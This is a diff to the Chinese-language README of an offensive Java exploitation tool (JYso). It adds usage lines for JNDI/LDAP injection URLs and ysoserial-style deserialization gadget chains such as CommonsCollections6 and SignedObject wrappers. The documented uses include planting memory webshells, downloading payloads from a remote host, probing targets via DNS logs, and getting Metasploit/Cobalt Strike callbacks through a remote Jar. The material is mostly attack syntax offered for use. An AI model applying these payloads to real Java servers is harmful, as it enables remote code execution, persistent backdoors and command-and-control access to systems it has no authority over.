@@ -211,8 +211,9 @@ ldap://127.0.0.1:1389/[Basic or TomcatBypass]/E-Meterpreter/msf/[msf_ip]/[msf_po
 - 命令 `EX-MS-WSFMSFromThread-...`：通过线程类加载器获取指定上下文系统内植入 Websphere Filter 型内存马
 
 + JNDI-Injection-Exploit 用法：
+  + shell后可以加额外参数，需要base64编码
 ```java
-ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[E-EX-MS-MemShellClass-...]
+ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[E-EX-MS-MemShellClass-...]/shell/base64params
 ```
 
 + ysoserial
@@ -315,8 +316,14 @@ ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[E-EX-MemShellClass]
 * 利用方式：
 * SignedObjectPayload -> 'CC:CommonsCollections6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000' 最后两个参数是反序列化的类型
 
++ JNDI-Injection-Exploit 用法：
 ```
-jndi:ldap://127.0.0.1:1389/Deserialization/SignedObject/command/Base64/CC:commonscollections6:[base64_encoded_cmd]:1::10000)
+ldap://127.0.0.1:1389/Deserialization/SignedObject/command/Base64/CC:commonscollections6:[base64_encoded_cmd]:1::10000)
+```
+
++ ysoserial
+```
+-y -g [Gadget] -p "CC:CommonsCollections6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000" 
 ```
 
 ---
@@ -475,6 +482,14 @@ base64 编码</font>。
 
 **命令执行示例**：
 
+jdni中同理
+
+```java
+ldap://127.0.0.1:1389/Deserialization/CommonsCollections1/command/Base64/[base64_encoded_DL-xxx.org])
+```
+
+**命令执行示例**:
+
 ```shell
 java -jar JYso-[version].jar -y -g CommonsCollections1 -p PB-lin-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==
 ```
@@ -521,6 +536,8 @@ java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'open -a Calculator.ap
 java -jar JYso-[version].jar -y -g CommonsCollections3 -p LF-/tmp/evil.class
 ```
 
+
+
 ## 1.7 URLDNS 探测目标类
 
 为了解决有反序列化利用点但是无链可用的状态，本项目提供了基于 URLDNS 探测目标类的功能。这条链会根据目标环境中不同的类是否存在来判断系统环境、依赖版本，主要包含如下表格中的内容：
@@ -561,6 +578,10 @@ java -jar JYso-[version].jar -y -g CommonsCollections3 -p LF-/tmp/evil.class
 java -jar JYso-[version].jar -y -g URLDNS -p 'all:xxxxxx.dns.log'
 ```
 
+```java
+ldap://127.0.0.1:1389/Deserialization/URLDNS/command/Base64/[base64_encoded_all:xxxxxx.dns.log])
+```
+
 ## 1.8 其他利用链的拓展
 
 对于 BeanShell1 及 Clojure 这两个基于脚本语言解析的漏利用方式。
@@ -575,10 +596,6 @@ java -jar JYso-[version].jar -y -g URLDNS -p 'all:xxxxxx.dns.log'
 与之前的扩展类似，这里也不放截图了。
 
 对于 BeanShell1，还通过 ScriptEngineManager 执行 JS 的方式支持回显或内存马的打入。使用方式同上：`EX-`
-
-### 2.4.5 MSF/CS 上线
-
-使用 MSF 的上线载荷配合远程 Jar 包调用完成 MSF 上线，后续可转 CS。
 
 ## 1.9 防御的绕过
 
@@ -638,3 +655,7 @@ jndi:ldap://127.0.0.1:1389/[Basic or TomcatBypass ]/command/base64/[base64cmd]
 ```
 -y -g [Gadget] -p "calc" 
 ```
+
+## 2.4 MSF/CS 上线
+
+使用 MSF 的上线载荷配合远程 Jar 包调用完成 MSF 上线，后续可转 CS。
